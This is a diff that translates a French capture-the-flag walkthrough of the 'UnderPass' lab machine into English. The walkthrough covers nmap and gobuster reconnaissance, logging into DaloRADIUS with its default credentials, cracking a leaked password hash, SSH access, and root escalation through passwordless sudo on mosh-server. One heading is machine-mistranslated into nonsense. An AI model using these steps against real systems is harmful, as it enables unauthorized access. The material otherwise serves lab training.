@@ -35,23 +35,23 @@ layout:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (2690).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2691).png" alt="" width="563"><figcaption></figcaption></figure>
 
 ### TCP
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.48 -oG allPorts
@@ -59,9 +59,9 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.48 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2692).png" alt=""><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 10.10.11.48 -oN targeted
@@ -71,9 +71,9 @@ nmap -sCV -p22,80 10.10.11.48 -oN targeted
 
 ### UDP
 
-**Scan des ports UDP les plus utilisés:**
+**Scan of the most used UDP ports:**
 
-Nous effectuons un scan des 100 ports UDP les plus courants :
+We perform a scan of the 100 most common UDP ports:
 
 ```bash
 nmap -sU --top-ports 100 --open -vvv -n 10.10.11.48 -oG allPortsUDP
@@ -81,12 +81,12 @@ nmap -sU --top-ports 100 --open -vvv -n 10.10.11.48 -oG allPortsUDP
 
 <figure><img src="../../../.gitbook/assets/image (860).png" alt=""><figcaption></figcaption></figure>
 
-* Ports identifiés : **161, 1812, 1813**.
+* Ports identified: **161, 1812, 1813**.
 
 <figure><img src="../../../.gitbook/assets/image (862).png" alt=""><figcaption></figcaption></figure>
 
 **Scan de version des services UDP :**\
-Nous ciblons les ports identifiés pour obtenir des informations supplémentaires :
+We target the identified ports for additional information:
 
 ```bash
 nmap -sUCV -p161,1812,1813 10.10.11.48 -oN targetedUDP
@@ -96,27 +96,27 @@ nmap -sUCV -p161,1812,1813 10.10.11.48 -oN targetedUDP
 
 **Observation initiale :**
 
-* Le domaine **underpass.htb** est découvert.
-* Un CMS nommé **DaloRADIUS** est identifié.
+* The domain **underpass.htb** is discovered.
+* A CMS named **DaloRADIUS** is identified.
 
 ## CMS - **DaloRADIUS**
 
 <figure><img src="../../../.gitbook/assets/image (847).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Scan des répertoires avec Gobuster :**\
-Nous explorons les répertoires du site web :
+**Scan directories with Gobuster:**\
+We explore the website directories:
 
 ```bash
 gobuster dir -u http://underpass.htb/daloradius/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
 ```
 
-Résultat : un répertoire nommé **`/app`** est découvert.
+Result: a directory named **`/app`** is discovered.
 
 <figure><img src="../../../.gitbook/assets/image (848).png" alt=""><figcaption></figcaption></figure>
 
-**Énumération des sous-répertoires :**<br>
+**Listing of subdirectories:**<br>
 
-En explorant **`/app`**, nous trouvons :
+By exploring **`/app`**, we find:
 
 ```bash
 gobuster dir -u http://underpass.htb/daloradius/app/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
@@ -124,44 +124,44 @@ gobuster dir -u http://underpass.htb/daloradius/app/ -w /usr/share/SecLists/Disc
 
 <figure><img src="../../../.gitbook/assets/image (849).png" alt=""><figcaption></figcaption></figure>
 
-* Une page de **login pour les utilisateurs**.
+* A **login page for users**.
 
 <figure><img src="../../../.gitbook/assets/image (850).png" alt=""><figcaption></figcaption></figure>
 
-* Une page de **login pour les opérateurs**.
+* A **login page for operators**.
 
 <figure><img src="../../../.gitbook/assets/image (851).png" alt=""><figcaption></figcaption></figure>
 
-**Accès avec les identifiants par défaut de DaloRADIUS :**\
-En testant les identifiants par défaut pour RADIUS :
+**Access with DaloRADIUS default credentials:**\
+By testing the default credentials for RADIUS:
 
 * **Nom d'utilisateur :** `administrator`
-* **Mot de passe :** `radius`\
-  Ces identifiants fonctionnent sur le panel des opérateurs.
+* **Password:** `radius`\
+These credentials work on the operator panel.
 
 <figure><img src="../../../.gitbook/assets/image (852).png" alt=""><figcaption></figcaption></figure>
 
 ### **Extraction d'informations sensibles:**
 
-Dans la section **Management**, nous trouvons un **nom d'utilisateur** et un **hash de mot de passe** :
+In the **Management** section we find a **username** and a **password hash**:
 
 * **Utilisateur :** `svcMosh`
 * **Hash :** `412DD4759978ACFCC81DEAB01B382403`
 
 <figure><img src="../../../.gitbook/assets/image (853).png" alt=""><figcaption></figcaption></figure>
 
-### **Crackage du mot de passe :**<br>
+### **Crackage you against the fit:**<br>
 
-Nous utilisons **CrackStation** pour décrypter le hash :
+We use **CrackStation** to decrypt the hash:
 
 {% embed url="https://crackstation.net/" %}
 
-**Mot de passe décrypté :** `underwaterfriends`
+**Decrypted password:** `underwaterfriends`
 
 <figure><img src="../../../.gitbook/assets/image (854).png" alt=""><figcaption></figcaption></figure>
 
-**Connexion SSH :**\
-Avec ces identifiants, nous accédons à la machine via SSH :
+**SSH connection:**\
+With these credentials, we access the machine via SSH:
 
 ```bash
 ssh svcMosh@underpass.htb
@@ -175,7 +175,7 @@ underwaterfriends
 
 ### SUDO - Mosh-Server
 
-En vérifiant les permissions avec la commande `sudo -l`, nous découvrons que l'utilisateur **svcMosh** peut exécuter le binaire **mosh-server** avec des privilèges administrateurs sans fournir de mot de passe
+By checking permissions with the `sudo -l` command, we discover that user **svcMosh** can run the **mosh-server** binary with administrator privileges without providing a password
 
 ```bash
 sudo -l
@@ -183,15 +183,15 @@ sudo -l
 
 <figure><img src="../../../.gitbook/assets/image (856).png" alt=""><figcaption></figcaption></figure>
 
-> Puisque vous avez la possibilité d'exécuter **mosh-server** en tant que root, vous pouvez exploiter cela pour établir une connexion avec **mosh** en utilisant **sudo** pour exécuter le serveur en tant qu'administrateur.
+> Since you have the option to run **mosh-server** as root, you can leverage this to establish a connection with **mosh** using **sudo** to run the server as administrator.
 
-La commande suivante va permettre d'exécuter **mosh-server** avec des privilèges root, puis d'établir une connexion avec le client **mosh** :
+The following command will run **mosh-server** with root privileges, then establish a connection with the **mosh** client:
 
 ```bash
 mosh --server="sudo /usr/bin/mosh-server" localhost
 ```
 
-Cela va permettre à **mosh** de se connecter au serveur **mosh-server** qui est exécuté en tant que root sur **localhost**. En utilisant cette méthode, vous aurez un accès privilégié à la machine avec des droits d'administrateur.
+This will allow **mosh** to connect to the server **mosh-server** which is running as root on **localhost**. Using this method you will have privileged access to the machine with administrator rights.
 
 <figure><img src="../../../.gitbook/assets/image (857).png" alt=""><figcaption></figcaption></figure>
 
